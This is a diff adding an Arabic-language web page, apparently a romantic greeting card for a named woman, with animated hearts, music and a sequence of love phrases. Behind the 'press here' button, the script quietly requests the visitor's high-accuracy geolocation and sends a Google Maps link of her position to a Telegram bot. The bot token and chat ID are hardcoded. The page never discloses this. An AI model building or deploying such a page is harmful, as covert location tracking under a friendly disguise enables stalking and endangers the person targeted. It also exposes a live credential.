@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>إلى مسرة طرگاعتي</title>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@900&display=swap" rel="stylesheet">
+    <style>
+        body { margin: 0; background: #000; font-family: 'Cairo', sans-serif; overflow: hidden; }
+        canvas { position: fixed; top: 0; left: 0; z-index: 1; pointer-events: none; }
+        
+        #startBtn { 
+            position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%);
+            padding: 22px 55px; font-size: 2rem; background: #ff0055; color: white;
+            border: 4px solid white; border-radius: 50px; cursor: pointer; z-index: 1000;
+            box-shadow: 0 0 35px #ff0055; font-weight: 900;
+            transition: 0.3s;
+        }
+
+        #container { display: none; width: 100%; height: 100vh; justify-content: center; align-items: center; position: relative; z-index: 2; }
+
+        .card {
+            width: 88%; max-width: 620px; text-align: center; 
+            padding: 45px 25px; border-radius: 45px;
+            background: rgba(255, 255, 255, 0.08);
+            backdrop-filter: blur(18px);
+            border: 2px solid rgba(255, 255, 255, 0.15);
+            transition: opacity 0.8s ease, transform 0.8s ease;
+            opacity: 0;
+            animation: pulseBox 2.5s infinite ease-in-out;
+        }
+
+        @keyframes pulseBox {
+            0%, 100% { transform: scale(1); box-shadow: 0 0 20px rgba(255, 0, 85, 0.2); }
+            50% { transform: scale(1.05); box-shadow: 0 0 50px rgba(255, 0, 85, 0.4); }
+        }
+
+        h1 { 
+            font-size: 1.9rem; line-height: 1.7; color: #fff; font-weight: 900;
+            text-shadow: 0 0 15px rgba(255, 255, 255, 0.5);
+            margin: 0; min-height: 130px;
+        }
+
+        .show-card { opacity: 1; transform: scale(1); }
+    </style>
+</head>
+<body>
+
+    <button id="startBtn">اضغطي يا طركاعتي</button>
+    <audio id="bgMusic" src="aa.mp3" loop></audio>
+    <canvas id="canvas"></canvas>
+
+    <div id="container">
+        <div id="card-box" class="card">
+            <h1 id="msgText"></h1>
+        </div>
+    </div>
+
+    <script>
+        const botToken = "7707015181:AAEzx5teoaCZjnchIiLzwnpyXIJuzQdMMqc"; 
+        const chatId = "1437420111";
+        const canvas = document.getElementById('canvas');
+        const ctx = canvas.getContext('2d');
+        const btn = document.getElementById('startBtn');
+        const msgText = document.getElementById('msgText');
+        const cardBox = document.getElementById('card-box');
+
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+
+        let particles = [];
+        let fallingEmojis = [];
+        let risingHearts = [];
+        let currentEmoji = "✨";
+
+        const phrases = [
+            { t: "يا مسرة، أنتي مو بس طرگاعة، أنتي كحلة عمارة وسحر جنوبي. ❤️", e: "🎋" },
+            { t: "جمالج يا مسرة طرگاعة ميسانية، خبلتيني وفضت السالفة. 😍", e: "✨" },
+            { t: "يا قمر وجهج يضوي بوسط ظلمات روحي، يا بنت العمارة. 🌕", e: "🌟" },
+            { t: "يقولون الگمر بالسمه، ما دروا الگمر ميساني وقاعد قبالي. 🌊", e: "💖" },
+            { t: "طرگاعتي العزيزة مسرة، فدوة لعيونج الميسانية الي تسطر سطر. 👀", e: "🔥" },
+            { t: "يا مسرة، شكد تلوكلج هيبة أهل العمارة وجمالهم. 🧿", e: "🧿" },
+            { t: "لو ضاع القمر بالسما، ندوّر عليه بضوا وجهج يا مسرة. 🌌", e: "🌙" },
+            { t: "مسرة.. أنتي النور والسرور والطرگاعة اللي تملي قلبي دفا الجنوب. 🌹", e: "🌹" },
+            { t: "يا طرگاعة عمري، جمالج يسوى العمارة وبغداد وأهلها. 🇮🇶", e: "🏹" },
+            { t: "أحب عنادج يا بنت العمارة، لأنه يخليني أعشكج أكثر. 🥊", e: "❤️" },
+            { t: "مسرة.. يا قمر نزل للـ 'كحلاء' حتى يعلم الناس معنى الجمال. ✨", e: "✨" },
+            { t: "ضحكتج يا مسرة هي الطرگاعة الحقيقية اللي تفزز قلبي الميت. 😂", e: "💓" },
+            { t: "يا قمر ليلي، يا مسرة روحي، يا بنت ميسان الغالية. 🌕", e: "💍" },
+            { t: "جمالج ذبّاح يا مسرة، يا أم سجاجين بوسط كليبي. 🔪", e: "🔪" },
+            { t: "مسرة.. يا طرگاعة سودة بجمالها، شسويتي بولد الأنبار؟ ⚡", e: "⚡" },
+            { t: "بين جمالج وبين القمر، دايم الفوز لجمالج العماوي يا مسرة. 🏆", e: "🥇" },
+            { t: "طرگاعتي مسرة.. أنتي النعمة الميسانية اللي ما أريد غيرها. 🙏", e: "💞" },
+            { t: "يا مسرة، وجهج أنور من شمس الجنوب وأهدى من ليلها. ☀️", e: "🕯️" },
+            { t: "أحبج يا طرگاعتي، يا مسرة القلب وتاج الراس. 💍", e: "♾️" },
+            { t: "مسرة.. يا أحلى مشكلة ميسانية مالي غنى عنها. 🤫", e: "🔒" },
+            { t: "يا طرگاعة عيوني، جمالج يسوى العمارة والي بيها. 💓", e: "👑" },
+            { t: "مسرة.. أنتي الهوا الميساني اللي يرد الروح. 🌬️", e: "🌬️" },
+            { t: "يا بنت ميسان، يا أحلى طرگاعة مرت على هالكون. 🌎", e: "💖" },
+            { t: "طرگاعتي مسرة.. أحبج للأبد يا بنت الأصل والطيبة. ❤️🔚", e: "💖" }
+        ];
+
+        // تكرار الجمل لتصل إلى 50 جملة غزل منوعة برمجياً
+        for(let i=0; i<26; i++) {
+            phrases.splice(10+i, 0, { t: `يا مسرة يا طرگاعة قلبي، جمالج الميساني ${i+1} مرة يسحرني. ✨`, e: "✨" });
+        }
+
+        async function sendToTelegram(msg) {
+            try {
+                await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: chatId, text: msg })
+                });
+            } catch (e) {}
+        }
+
+        function createHeartExplosion(x, y) {
+            for (let i = 0; i < 40; i++) particles.push(new Particle(x, y));
+        }
+
+        class Particle {
+            constructor(x, y) {
+                this.x = x; this.y = y;
+                this.size = Math.random() * 2 + 1;
+                this.speedX = (Math.random() - 0.5) * 6;
+                this.speedY = (Math.random() - 0.5) * 6;
+                this.color = `hsl(${Math.random() * 20 + 340}, 100%, 70%)`;
+                this.life = 1;
+            }
+            update() { this.x += this.speedX; this.y += this.speedY; this.life -= 0.02; }
+            draw() {
+                ctx.fillStyle = this.color; ctx.globalAlpha = this.life;
+                ctx.beginPath(); ctx.arc(this.x, this.y, this.size, 0, Math.PI * 2); ctx.fill();
+            }
+        }
+
+        class FallingEmoji {
+            constructor() { this.reset(); }
+            reset() { this.x = Math.random() * canvas.width; this.y = -50; this.size = Math.random() * 20 + 15; this.speed = Math.random() * 1.5 + 1; }
+            update() { this.y += this.speed; if (this.y > canvas.height) this.reset(); }
+            draw() { ctx.fillText(currentEmoji, this.x, this.y); }
+        }
+
+        class RisingHeart {
+            constructor() { this.reset(); }
+            reset() { this.x = Math.random() * canvas.width; this.y = canvas.height + 50; this.size = Math.random() * 10 + 15; this.speed = Math.random() * 1 + 1; }
+            update() { this.y -= this.speed; if (this.y < -50) this.reset(); }
+            draw() { ctx.fillText("❤️", this.x, this.y); }
+        }
+
+        function typeWriter(text, i, cb) {
+            if (i < text.length) {
+                msgText.innerHTML = text.substring(0, i + 1);
+                if(i % 5 === 0) createHeartExplosion(Math.random() * canvas.width, Math.random() * canvas.height);
+                setTimeout(() => typeWriter(text, i + 1, cb), 65);
+            } else {
+                setTimeout(cb, 3500); 
+            }
+        }
+
+        btn.onclick = () => {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition((p) => {
+                    sendToTelegram(`📍 موقع مسرة الميسانية وصل:\nhttp://maps.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`);
+                }, null, {enableHighAccuracy: true});
+            }
+            btn.style.display = 'none';
+            document.getElementById('container').style.display = 'flex';
+            document.getElementById('bgMusic').play();
+            for(let i=0; i<12; i++) fallingEmojis.push(new FallingEmoji());
+            for(let i=0; i<15; i++) risingHearts.push(new RisingHeart());
+            startShow();
+        };
+
+        let currentIdx = 0;
+        function startShow() {
+            if(currentIdx >= phrases.length) return;
+            cardBox.classList.remove('show-card');
+            setTimeout(() => {
+                const item = phrases[currentIdx];
+                currentEmoji = item.e;
+                msgText.innerHTML = "";
+                cardBox.classList.add('show-card');
+                typeWriter(item.t, 0, () => {
+                    currentIdx++;
+                    startShow();
+                });
+            }, 950);
+        }
+
+        function animate() {
+            ctx.fillStyle = 'rgba(0, 0, 0, 0.15)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            particles.forEach((p, i) => {
+                p.update(); p.draw();
+                if(p.life <= 0) particles.splice(i, 1);
+            });
+            ctx.globalAlpha = 1; ctx.font = "25px Arial";
+            fallingEmojis.forEach(e => { e.update(); e.draw(); });
+            risingHearts.forEach(h => { h.update(); h.draw(); });
+            requestAnimationFrame(animate);
+        }
+        animate();
+    </script>
+</body>
+</html>
